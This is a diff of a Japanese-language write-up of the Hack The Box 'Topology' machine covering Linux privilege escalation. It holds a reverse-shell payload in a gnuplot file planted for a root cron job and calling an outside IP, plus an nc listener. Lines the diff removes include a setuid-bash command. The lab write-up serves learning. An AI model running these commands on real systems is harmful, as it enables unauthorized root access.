@@ -212,38 +212,60 @@ tcp6       0      0 :::22                   :::*                    LISTEN      
 
 ```
 
-CVE-2021-3560-Polkit-Privilege-Esclation が
+CVE-2021-3560-Polkit-Privilege-Esclation が狙えそう。
+
+>**Polkit**(旧名**PolicyKit**)とは、[Unix系](https://ja.wikipedia.org/wiki/Unix%E7%B3%BB "Unix系")オペレーティングシステムで、システム全体の権限を制御するためのアプリケーション開発ツールキットである。このライブラリによって、特権を持たないプロセスが、特権を持つプロセスと通信することができるようになる。[sudo](https://ja.wikipedia.org/wiki/Sudo "Sudo")のようなコマンドと比較すると、プロセス全体に対して特権を与えることはしない。しかし、1つのポリシーで、より細かなポリシーをシステム全体に対して適用できるという特徴がある。
+>(wikipediaより)
+
+試してみたが、"Gnome-Control-Center"というプロセスが動いていないため、刺さらなかった。
+
+
+サーバのホームディレクトリに #pspy64 スクリプトがあった。
+
+https://github.com/DominicBreuker/pspy
+> pspy is a command line tool designed to snoop on processes without need for root permissions. It allows you to see commands run by other users, cron jobs, etc. as they execute. Great for enumeration of Linux systems in CTFs. Also great to demonstrate your colleagues why passing secrets as arguments on the command line is a bad idea.
+
+
+それを実行すると、下記ログが表示できた。
+
+cron jobにて、/opt/gnuplot/以下にpltファイルを置くと、自動的に実行してもらえそうだ。
 
 ```
--bash-5.0$ ps aux|grep pol
-root          83  0.0  0.0      0     0 ?        I<   Aug13   0:00 [edac-poller]
-root         211  0.0  0.0      0     0 ?        I<   Aug13   0:00 [mpt_poll_0]
-avahi        700  0.0  0.0   8528  3640 ?        Ss   Aug13   0:00 avahi-daemon: running [topology.local]
-root         721  0.0  0.2 234572  8868 ?        Ssl  Aug13   0:00 /usr/lib/policykit-1/polkitd --no-debug
-vdaisley   63666  0.0  0.0   8900   720 pts/1    S+   06:08   0:00 grep pol
+2023/08/14 08:18:01 CMD: UID=0     PID=99011  | /usr/sbin/CRON -f 
+2023/08/14 08:18:01 CMD: UID=0     PID=99014  | /usr/sbin/CRON -f 
+2023/08/14 08:18:01 CMD: UID=0     PID=99013  | /bin/sh -c find "/opt/gnuplot" -name "*.plt" -exec gnuplot {} \; 
+2023/08/14 08:18:01 CMD: UID=0     PID=99021  | gnuplot /opt/gnuplot/loadplot.plt 
+2023/08/14 08:18:01 CMD: UID=0     PID=99020  | cut -d   -f3,7 
+2023/08/14 08:18:01 CMD: UID=0     PID=99019  | tr -s   
+2023/08/14 08:18:01 CMD: UID=0     PID=99018  | grep enp 
+2023/08/14 08:18:01 CMD: UID=0     PID=99017  | netstat -i 
+2023/08/14 08:18:01 CMD: UID=0     PID=99016  | /bin/sh /opt/gnuplot/getdata.sh 
+2023/08/14 08:18:01 CMD: UID=0     PID=99015  | find /opt/gnuplot -name *.plt -exec gnuplot {} ; 
+2023/08/14 08:18:01 CMD: UID=0     PID=99025  | /bin/sh /opt/gnuplot/getdata.sh 
+2023/08/14 08:18:01 CMD: UID=0     PID=99024  | /bin/sh /opt/gnuplot/getdata.sh 
 ```
 
-### WinPEAS
-#WinPEAS というツールをvictim上で実行すると、エスカレーションするための各種情報を表示することができる。
-実行結果のうち、赤文字になっている箇所が脆弱性があり、権限昇格できる情報とのこと。
+[gnuplot のリバースシェル](https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/gnuplot-privilege-escalation/)を狙うと、うまくささった。
 
-[WinPEASの実行ファイル](https://github.com/carlospolop/PEASS-ng/blob/master/winPEAS/winPEASexe/binaries/x64/Release/winPEASx64.exe)l
-
-[WinPEASの詳細説明](https://book.hacktricks.xyz/windows/windows-local-privilege-escalation)
-
-
-### viの権限昇格
-[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
-[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
-
-### bashのセットUIDビット
-
-```
-chmod u+s /usr/bin/bash
+```local
+$ ┌──(kali㉿kali)-[~/htb/topology/CVE-2021-3560-Polkit-Privilege-Esclation]
+└─$ nc -lnvp 4242  
 ```
 
--pオプションをつけることで、bashの所有者rootとしてログインできる。
 ```victim
-sau@pc:~$ bash -p
-bash-5.0# 
+-bash-5.0$ cat reverse.plt
+# Reverse shell
+system "bash -c 'bash -i >& /dev/tcp/10.10.14.16/4242 0>&1'"
+
+-bash-5.0$ cp reverse.plt  /opt/gnuplot/  
+
 ```
+
+#### pspy
+
+Cron jobを知りたい　→ pspy を使う　
+https://github.com/DominicBreuker/pspy#ctf-example-from-hack-the-box
+
+> ### CTF example from Hack The Box
+> Below is an example from the machine Shrek from [Hack The Box](https://www.hackthebox.eu/). In this CTF challenge, the task is to exploit a hidden cron job that's changing ownership of all files in a folder. The vulnerability is the insecure use of a wildcard together with chmod ([details](https://www.defensecode.com/public/DefenseCode_Unix_WildCards_Gone_Wild.txt) for the interested reader). It requires substantial guesswork to find and exploit it. With pspy though, the cron job is easy to find and analyse:
+
